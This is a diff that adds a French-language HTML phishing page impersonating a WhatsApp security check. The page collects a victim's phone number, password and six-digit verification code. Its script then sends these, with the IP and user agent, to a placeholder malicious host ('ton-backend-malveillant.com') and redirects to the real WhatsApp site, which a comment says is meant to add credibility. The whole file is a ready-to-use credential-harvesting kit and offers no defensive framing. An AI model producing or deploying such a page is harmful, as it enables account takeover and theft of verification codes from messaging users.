@@ -1,0 +1,163 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Vérification WhatsApp | Sécurité Compte</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f0f2f5;
+            margin: 0;
+            padding: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+        .container {
+            width: 90%;
+            max-width: 400px;
+            background: white;
+            border-radius: 12px;
+            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.1);
+            padding: 30px;
+            text-align: center;
+        }
+        .whatsapp-logo {
+            width: 60px;
+            height: 60px;
+            margin: 0 auto 20px;
+            background: linear-gradient(45deg, #52b546, #34a853);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: white;
+            font-weight: bold;
+            font-size: 24px;
+        }
+        h1 {
+            color: #128C7E;
+            margin-bottom: 10px;
+            font-weight: 600;
+        }
+        p {
+            color: #666;
+            margin-bottom: 25px;
+            line-height: 1.4;
+        }
+        .input-group {
+            margin-bottom: 15px;
+            text-align: left;
+        }
+        label {
+            display: block;
+            margin-bottom: 5px;
+            color: #333;
+            font-weight: 500;
+        }
+        input {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #ddd;
+            border-radius: 6px;
+            font-size: 16px;
+            box-sizing: border-box;
+        }
+        input:focus {
+            outline: none;
+            border-color: #128C7E;
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            background: #52b546;
+            color: white;
+            border: none;
+            border-radius: 6px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background 0.3s;
+        }
+        button:hover {
+            background: #34a853;
+        }
+        .footer {
+            margin-top: 20px;
+            font-size: 12px;
+            color: #999;
+        }
+        .footer a {
+            color: #128C7E;
+            text-decoration: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="whatsapp-logo">📱</div>
+        <h1>WhatsApp</h1>
+        <p>Pour des raisons de sécurité, nous devons vérifier votre identité.</p>
+        <p>Veuillez entrer votre numéro de téléphone et votre mot de passe.</p>
+
+        <form id="phishingForm">
+            <div class="input-group">
+                <label for="phone">Numéro de téléphone</label>
+                <input type="tel" id="phone" name="phone" placeholder="+33 6 XX XX XX XX" required>
+            </div>
+            <div class="input-group">
+                <label for="password">Mot de passe WhatsApp</label>
+                <input type="password" id="password" name="password" placeholder="Votre mot de passe" required>
+            </div>
+            <div class="input-group">
+                <label for="code">Code de vérification (6 chiffres)</label>
+                <input type="text" id="code" name="code" placeholder="123456" required>
+            </div>
+            <button type="submit">Valider</button>
+        </form>
+
+        <div class="footer">
+            <p>© 2023 WhatsApp Security Team | <a href="#">Conditions d'utilisation</a></p>
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('phishingForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            const phone = document.getElementById('phone').value;
+            const password = document.getElementById('password').value;
+            const code = document.getElementById('code').value;
+
+            // Envoi des données à un serveur distant (via fetch ou formulaire caché)
+            fetch('https://ton-backend-malveillant.com/log', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    phone: phone,
+                    password: password,
+                    code: code,
+                    ip: '{{user_ip}}', // À remplacer par l'IP réelle du visiteur
+                    user_agent: navigator.userAgent
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                if (data.success) {
+                    alert('Votre compte a été vérifié avec succès !');
+                    window.location.href = 'https://web.whatsapp.com'; // Redirection vers WhatsApp pour renforcer la crédibilité
+                } else {
+                    alert('Erreur : Veuillez réessayer.');
+                }
+            })
+            .catch(error => {
+                console.error('Erreur:', error);
+                alert('Une erreur est survenue. Veuillez contacter le support.');
+            });
+        });
+    </script>
+</body>
+</html>
